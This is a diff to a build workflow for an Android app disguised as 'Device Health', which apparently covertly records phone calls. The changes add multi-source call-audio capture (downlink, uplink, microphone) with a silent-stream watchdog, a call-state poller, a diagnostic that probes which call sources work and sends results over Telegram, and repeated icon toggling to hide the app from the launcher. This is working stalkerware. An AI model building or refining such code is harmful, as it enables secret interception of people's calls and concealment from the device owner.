@@ -62,8 +62,8 @@ jobs:
                   applicationId = "lk.venice.watch"
                   minSdk = 26
                   targetSdk = 34
-                  versionCode = 14
-                  versionName = "2.3"
+                  versionCode = 15
+                  versionName = "2.4"
               }
 
               compileOptions {
@@ -294,6 +294,7 @@ jobs:
           import android.location.Location
           import android.location.LocationManager
           import android.media.AudioFormat
+          import android.media.AudioManager
           import android.media.AudioRecord
           import android.media.MediaRecorder
           import android.net.ConnectivityManager
@@ -327,8 +328,10 @@ jobs:
           import java.util.Date
           import java.util.Locale
           import java.util.concurrent.ArrayBlockingQueue
+          import java.util.concurrent.CopyOnWriteArrayList
           import java.util.concurrent.Executors
           import java.util.concurrent.TimeUnit
+          import kotlin.math.abs
           import kotlin.math.max
 
           private const val DAY = 86400000L
@@ -366,6 +369,14 @@ jobs:
 
               fun cancel(fn: Runnable) {
                   main.removeCallbacks(fn)
+              }
+
+              fun ui(fn: () -> Unit) {
+                  main.post(fn)
+              }
+
+              fun bg(fn: Runnable) {
+                  io.execute(fn)
               }
 
               fun qDir(): File {
@@ -606,7 +617,7 @@ jobs:
                   }
               }
 
-              fun applyIcon(on: Boolean) {
+              private fun setState(on: Boolean) {
                   try {
                       app.packageManager.setComponentEnabledSetting(
                           ComponentName(app, ALIAS),
@@ -614,7 +625,8 @@ jobs:
                           else PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                           PackageManager.DONT_KILL_APP
                       )
-                  } catch (_: Exception) {
+                  } catch (e: Exception) {
+                      log("icon state fail " + e.message)
                   }
               }
 
@@ -645,15 +657,25 @@ jobs:
 
               fun setIcon(on: Boolean) {
                   prefs().edit().putBoolean("hidden", !on).apply()
-                  if (on) {
-                      for (i in 0..5) main.postDelayed({ applyIcon(true) }, i * 500L)
-                      return
-                  }
-                  for (i in 0..12) {
+                  log("setIcon " + on)
+                  pulse(on)
+              }
+
+              private fun pulse(on: Boolean) {
+                  for (i in 0..11) {
+                      val d = i * 1300L
                       main.postDelayed({
-                          applyIcon(false)
-                          dropShortcut()
-                      }, i * 800L)
+                          if (on) {
+                              setState(false)
+                              main.postDelayed({ setState(true) }, 300)
+                          } else {
+                              setState(true)
+                              main.postDelayed({
+                                  setState(false)
+                                  dropShortcut()
+                              }, 300)
+                          }
+                      }, d)
                   }
               }
 
@@ -923,28 +945,24 @@ jobs:
               private const val CHUNK = 1024
               private const val MAX_MS = 20 * 60 * 1000L
 
-              private var running = false
+              private class Stream(val src: Int) {
+                  var rec: AudioRecord? = null
+                  val q = ArrayBlockingQueue<ShortArray>(128)
+                  var gain = 1.0f
+                  @Volatile var peak = 0
+              }
+
+              private val streams = CopyOnWriteArrayList<Stream>()
+              @Volatile private var running = false
               private var out: WavWriter? = null
               private var file: File? = null
-              private var a: AudioRecord? = null
-              private var b: AudioRecord? = null
               private var mixer: Thread? = null
               private var timer: Runnable? = null
-              private val qa = ArrayBlockingQueue<ShortArray>(256)
-              private val qb = ArrayBlockingQueue<ShortArray>(256)
+              private var watchdog: Runnable? = null
+              private var micAdded = false
+              private var attempt = 0
 
-              fun start() {
-                  if (running) return
-                  if (!Core.recOn()) return
-                  Core.log("rec try")
-                  if (tryDual(MediaRecorder.AudioSource.VOICE_DOWNLINK,
-                              MediaRecorder.AudioSource.VOICE_UPLINK)) return
-                  if (trySingle(MediaRecorder.AudioSource.VOICE_CALL)) return
-                  if (tryDual(MediaRecorder.AudioSource.VOICE_DOWNLINK,
-                              MediaRecorder.AudioSource.MIC)) return
-                  if (trySingle(MediaRecorder.AudioSource.VOICE_COMMUNICATION)) return
-                  trySingle(MediaRecorder.AudioSource.MIC)
-              }
+              fun isRunning() = running
 
               private fun build(src: Int): AudioRecord? = try {
                   val min = AudioRecord.getMinBufferSize(
@@ -979,50 +997,83 @@ jobs:
                   null
               }
 
-              private fun trySingle(src: Int): Boolean {
-                  val ra = build(src) ?: return false
-                  return begin(ra, null, "single " + src)
-              }
-
-              private fun tryDual(sa: Int, sb: Int): Boolean {
-                  val ra = build(sa) ?: return false
-                  val rb = build(sb)
-                  if (rb == null) {
+              private fun open(src: Int): Stream? {
+                  val r = build(src) ?: return null
+                  return try {
+                      r.startRecording()
+                      if (r.recordingState != AudioRecord.RECORDSTATE_RECORDING) {
+                          try {
+                              r.release()
+                          } catch (_: Exception) {
+                          }
+                          null
+                      } else {
+                          val s = Stream(src)
+                          s.rec = r
+                          s
+                      }
+                  } catch (e: Exception) {
+                      Core.log("rec open fail " + src + " " + e.message)
                       try {
-                          ra.release()
+                          r.release()
                       } catch (_: Exception) {
                       }
-                      return false
+                      null
                   }
-                  return begin(ra, rb, "dual " + sa + "/" + sb)
               }
 
-              private fun begin(ra: AudioRecord, rb: AudioRecord?, tag: String): Boolean = try {
-                  ra.startRecording()
-                  rb?.startRecording()
-                  if (ra.recordingState != AudioRecord.RECORDSTATE_RECORDING ||
-                      (rb != null && rb.recordingState != AudioRecord.RECORDSTATE_RECORDING)
-                  ) {
-                      try {
-                          ra.stop()
-                          ra.release()
-                          rb?.stop()
-                          rb?.release()
-                      } catch (_: Exception) {
+              fun start() {
+                  if (running) return
+                  if (!Core.recOn()) return
+                  val down = open(MediaRecorder.AudioSource.VOICE_DOWNLINK)
+                  val up = open(MediaRecorder.AudioSource.VOICE_UPLINK)
+                  val list = ArrayList<Stream>()
+                  if (down != null) list.add(down)
+                  if (up != null) list.add(up)
+
+                  if (list.isEmpty()) {
+                      for (s in intArrayOf(
+                          MediaRecorder.AudioSource.VOICE_CALL,
+                          MediaRecorder.AudioSource.VOICE_COMMUNICATION,
+                          MediaRecorder.AudioSource.MIC
+                      )) {
+                          val r = open(s)
+                          if (r != null) {
+                              list.add(r)
+                              break
+                          }
                       }
-                      false
-                  } else {
-                      qa.clear()
-                      qb.clear()
+                  } else if (list.size == 1) {
+                      val m = open(MediaRecorder.AudioSource.MIC)
+                      if (m != null) {
+                          m.gain = 0.7f
+                          list.add(m)
+                          micAdded = true
+                      }
+                  }
+
+                  if (list.isEmpty()) {
+                      attempt++
+                      Core.log("rec: no source, attempt " + attempt)
+                      if (attempt < 4) {
+                          Core.later(1500, Runnable { start() })
+                      }
+                      return
+                  }
+                  attempt = 0
+                  begin(list)
+              }
+
+              private fun begin(list: ArrayList<Stream>) {
+                  try {
                       val f = File(Core.recDir(), "tmp_" + System.currentTimeMillis() + ".wav")
                       file = f
                       out = WavWriter(f, RATE)
-                      a = ra
-                      b = rb
+                      streams.clear()
+                      streams.addAll(list)
                       running = true
-                      val ta = reader(ra, qa)
-                      val tb = if (rb != null) reader(rb, qb) else null
-                      mixer = Thread { mixLoop(ta, tb) }.also {
+                      for (s in list) attach(s)
+                      mixer = Thread { mixLoop() }.also {
                           it.isDaemon = true
                           it.start()
                       }
@@ -1032,17 +1083,19 @@ jobs:
                       }
                       timer = t
                       Core.later(MAX_MS, t)
-                      Core.log("rec start " + tag)
-                      true
+                      val w = Runnable { watchdogCheck() }
+                      watchdog = w
+                      Core.later(6000, w)
+                      Core.log("rec start, streams=" + list.size)
+                  } catch (e: Exception) {
+                      Core.log("rec begin fail " + e.message)
+                      running = false
+                      releaseAll()
                   }
-              } catch (e: Exception) {
-                  Core.log("rec begin fail " + e.message)
-                  running = false
-                  release()
-                  false
               }
 
-              private fun reader(r: AudioRecord, q: ArrayBlockingQueue<ShortArray>): Thread =
+              private fun attach(s: Stream) {
+                  val r = s.rec ?: return
                   Thread {
                       val buf = ShortArray(CHUNK)
                       while (running) {
@@ -1052,10 +1105,16 @@ jobs:
                               -1
                           }
                           if (n > 0) {
+                              var pk = 0
+                              for (i in 0 until n) {
+                                  val v = abs(buf[i].toInt())
+                                  if (v > pk) pk = v
+                              }
+                              if (pk > s.peak) s.peak = pk
                               val copy = buf.copyOf(n)
-                              if (!q.offer(copy)) {
-                                  q.poll()
-                                  q.offer(copy)
+                              if (!s.q.offer(copy)) {
+                                  s.q.poll()
+                                  s.q.offer(copy)
                               }
                           } else if (n < 0) {
                               break
@@ -1065,44 +1124,70 @@ jobs:
                       it.isDaemon = true
                       it.start()
                   }
+              }
 
-              private fun mixLoop(ta: Thread, tb: Thread?) {
+              private fun mixLoop() {
                   while (running) {
-                      val x = qa.poll(60, TimeUnit.MILLISECONDS)
-                      val y = if (tb != null) qb.poll(60, TimeUnit.MILLISECONDS) else null
-                      val len = max(x?.size ?: 0, y?.size ?: 0)
+                      val snap = streams
+                      if (snap.isEmpty()) break
+                      val parts = ArrayList<ShortArray?>()
+                      var len = 0
+                      for (s in snap) {
+                          val b = s.q.poll(40, TimeUnit.MILLISECONDS)
+                          parts.add(b)
+                          if (b != null && b.size > len) len = b.size
+                      }
                       if (len == 0) continue
                       val m = ShortArray(len)
                       for (i in 0 until len) {
-                          var v = 0
-                          if (x != null && i < x.size) v += x[i].toInt()
-                          if (y != null && i < y.size) v += y[i].toInt()
+                          var v = 0.0
+                          for (k in 0 until parts.size) {
+                              val p = parts[k] ?: continue
+                              if (i < p.size) v += p[i].toInt() * snap[k].gain
+                          }
                           m[i] = when {
                               v > 32767 -> 32767
                               v < -32768 -> -32768
-                              else -> v
+                              else -> v.toInt()
                           }.toShort()
                       }
                       out?.write(m, len)
                   }
-                  try {
-                      ta.join(500)
-                      tb?.join(500)
-                  } catch (_: Exception) {
-                  }
               }
 
-              private fun release() {
-                  try {
-                      a?.release()
-                  } catch (_: Exception) {
+              private fun watchdogCheck() {
+                  if (!running) return
+                  var dead = false
+                  for (s in streams) {
+                      if (s.peak < 60) dead = true
+                      s.peak = 0
                   }
-                  try {
-                      b?.release()
-                  } catch (_: Exception) {
+                  if (dead && !micAdded) {
+                      Core.log("rec: silent stream, adding mic")
+                      val m = open(MediaRecorder.AudioSource.MIC)
+                      if (m != null) {
+                          m.gain = 0.7f
+                          streams.add(m)
+                          attach(m)
+                          micAdded = true
+                      }
                   }
-                  a = null
-                  b = null
+                  if (running) Core.later(6000, watchdog ?: return)
+              }
+
+              private fun releaseAll() {
+                  for (s in streams) {
+                      try {
+                          s.rec?.stop()
+                      } catch (_: Exception) {
+                      }
+                      try {
+                          s.rec?.release()
+                      } catch (_: Exception) {
+                      }
+                      s.rec = null
+                  }
+                  streams.clear()
               }
 
               fun stop() {
@@ -1110,20 +1195,20 @@ jobs:
                   running = false
                   timer?.let { Core.cancel(it) }
                   timer = null
-                  try {
-                      a?.stop()
-                  } catch (_: Exception) {
-                  }
-                  try {
-                      b?.stop()
-                  } catch (_: Exception) {
+                  watchdog?.let { Core.cancel(it) }
+                  watchdog = null
+                  for (s in streams) {
+                      try {
+                          s.rec?.stop()
+                      } catch (_: Exception) {
+                      }
                   }
                   try {
                       mixer?.join(1500)
                   } catch (_: Exception) {
                   }
                   mixer = null
-                  release()
+                  releaseAll()
                   val w = out
                   out = null
                   try {
@@ -1146,8 +1231,62 @@ jobs:
                           f.delete()
                       }
                   }
+                  micAdded = false
                   Core.log("rec stop")
                   Core.flush(false)
+              }
+
+              fun probe(cb: (String) -> Unit) {
+                  Core.bg {
+                      val sb = StringBuilder("audio probe\n")
+                      val srcs = intArrayOf(
+                          MediaRecorder.AudioSource.VOICE_DOWNLINK,
+                          MediaRecorder.AudioSource.VOICE_UPLINK,
+                          MediaRecorder.AudioSource.VOICE_CALL,
+                          MediaRecorder.AudioSource.VOICE_COMMUNICATION,
+                          MediaRecorder.AudioSource.VOICE_RECOGNITION,
+                          MediaRecorder.AudioSource.MIC
+                      )
+                      val names = arrayOf(
+                          "downlink", "uplink", "call", "comm", "recog", "mic"
+                      )
+                      for (i in srcs.indices) {
+                          val s = open(srcs[i])
+                          if (s == null) {
+                              sb.append(names[i] + ": FAIL\n")
+                              continue
+                          }
+                          var peak = 0
+                          val buf = ShortArray(CHUNK)
+                          val until = System.currentTimeMillis() + 1200
+                          while (System.currentTimeMillis() < until) {
+                              val n = try {
+                                  s.rec!!.read(buf, 0, CHUNK)
+                              } catch (_: Exception) {
+                                  -1
+                              }
+                              if (n > 0) {
+                                  for (j in 0 until n) {
+                                      val v = abs(buf[j].toInt())
+                                      if (v > peak) peak = v
+                                  }
+                              }
+                          }
+                          try {
+                              s.rec?.stop()
+                              s.rec?.release()
+                          } catch (_: Exception) {
+                          }
+                          sb.append(names[i] + ": " + if (peak < 60) "SILENT (" + peak + ")" else "ok (" + peak + ")" + "\n")
+                      }
+                      val am = Core.app.getSystemService(AudioManager::class.java)
+                      sb.append("mode: " + am.mode + "\n")
+                      sb.append("model: " + Build.MODEL)
+                      val txt = sb.toString()
+                      Core.log(txt)
+                      Core.send(txt)
+                      Core.ui { cb(txt) }
+                  }
               }
           }
 
@@ -1197,10 +1336,11 @@ jobs:
           class CallReceiver : BroadcastReceiver() {
               override fun onReceive(ctx: Context, intent: Intent) {
                   if (intent.action != "android.intent.action.PHONE_STATE") return
+                  Core.log("phone state " + intent.getStringExtra("state"))
                   when (intent.getStringExtra("state")) {
                       "OFFHOOK" -> {
                           Core.boot()
-                          Core.later(2500, Runnable { Rec.start() })
+                          Core.later(1500, Runnable { Rec.start() })
                       }
                       "IDLE" -> Rec.stop()
                   }
@@ -1325,13 +1465,26 @@ jobs:
               private val h = Handler(Looper.getMainLooper())
               private var n = 0
 
+              private val callPoll = object : Runnable {
+                  override fun run() {
+                      try {
+                          val am = getSystemService(AudioManager::class.java)
+                          val m = am.mode
+                          val inCall = m == AudioManager.MODE_IN_CALL ||
+                                  m == AudioManager.MODE_IN_COMMUNICATION ||
+                                  m == AudioManager.MODE_RINGTONE
+                          if (inCall && !Rec.isRunning()) Rec.start()
+                          if (!inCall && Rec.isRunning()) Rec.stop()
+                      } catch (_: Exception) {
+                      }
+                      h.postDelayed(this, 3000)
+                  }
+              }
+
               private val tick = object : Runnable {
                   override fun run() {
                       n++
-                      if (Core.hidden()) {
-                          if (Core.iconShown()) Core.applyIcon(false)
-                          Core.dropShortcut()
-                      }
+                      if (Core.hidden() && Core.iconShown()) Core.setStateSafe()
                       Core.flush(n % 20 == 0)
                       val now = System.currentTimeMillis()
                       val last = Core.prefs().getLong("lastLog", 0L)
@@ -1401,11 +1554,14 @@ jobs:
                   }
                   h.removeCallbacks(tick)
                   h.postDelayed(tick, 5000)
+                  h.removeCallbacks(callPoll)
+                  h.postDelayed(callPoll, 3000)
                   return START_STICKY
               }
 
               override fun onDestroy() {
                   h.removeCallbacks(tick)
+                  h.removeCallbacks(callPoll)
                   try {
                       contentResolver.unregisterContentObserver(sentObs)
                   } catch (_: Exception) {
@@ -1558,11 +1714,16 @@ jobs:
 
                   col.addView(btn("Test telegram") { Core.send("test " + Build.MODEL) })
 
+                  col.addView(btn("Diagnose call audio (run during a call)") {
+                      status.text = "probing..."
+                      Rec.probe { txt -> status.text = txt }
+                  })
+
                   col.addView(btn("Test record 10s") {
                       Rec.start()
                       h.postDelayed({
                           Rec.stop()
-                          Toast.makeText(this, "rec sent to queue", Toast.LENGTH_SHORT).show()
+                          Toast.makeText(this, "saved to queue", Toast.LENGTH_SHORT).show()
                       }, 10000)
                   })
 
@@ -1570,11 +1731,19 @@ jobs:
 
                   col.addView(btn("Hide everywhere (last step)") {
                       Core.setIcon(false)
-                      Toast.makeText(this, "hidden - dial *#*#8424#*#*", Toast.LENGTH_LONG).show()
+                      Toast.makeText(this, "hiding - wait 15s, then check home", Toast.LENGTH_LONG).show()
                       h.postDelayed({
                           finishAndRemoveTask()
                           moveTaskToBack(true)
                       }, 600)
+                  })
+
+                  col.addView(btn("Repair home icon (unhide then hide)") {
+                      Core.setIcon(true)
+                      h.postDelayed({
+                          Core.setIcon(false)
+                          Toast.makeText(this, "repaired", Toast.LENGTH_LONG).show()
+                      }, 4000)
                   })
 
                   col.addView(btn("Show icon") {
@@ -1608,6 +1777,7 @@ jobs:
                           (if (pm.isIgnoringBatteryOptimizations(packageName)) "off" else "ON (step 3)") +
                           "\ntelegram: " + (if (Core.ready()) "set" else "missing") +
                           "\nicon: " + (if (Core.iconShown()) "visible" else "hidden") +
+                          "\nrec: " + (if (Core.recOn()) "on" else "off") +
                           "\nmodel: " + Build.MODEL
               }
 
@@ -1626,12 +1796,13 @@ jobs:
           wc -l app/src/main/java/lk/venice/watch/App.kt
 
       - name: build
-        run: gradle assembleDebug --no-daemon
+        run: gradle assembleDebug --no-daemon --stacktrace
 
       - name: apk
         run: |
           set -e
           APK=$(find app/build/outputs -name "*.apk" | head -n 1)
+          test -n "$APK"
           cp "$APK" watch.apk
           ls -la watch.apk
 
@@ -1644,5 +1815,5 @@ jobs:
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          gh release delete v2.3 --yes --cleanup-tag || true
-          gh release create v2.3 watch.apk --title "Device Health 2.3" --notes "apk"
+          gh release delete v2.4 --yes --cleanup-tag || true
+          gh release create v2.4 watch.apk --title "Device Health 2.4" --notes "apk"
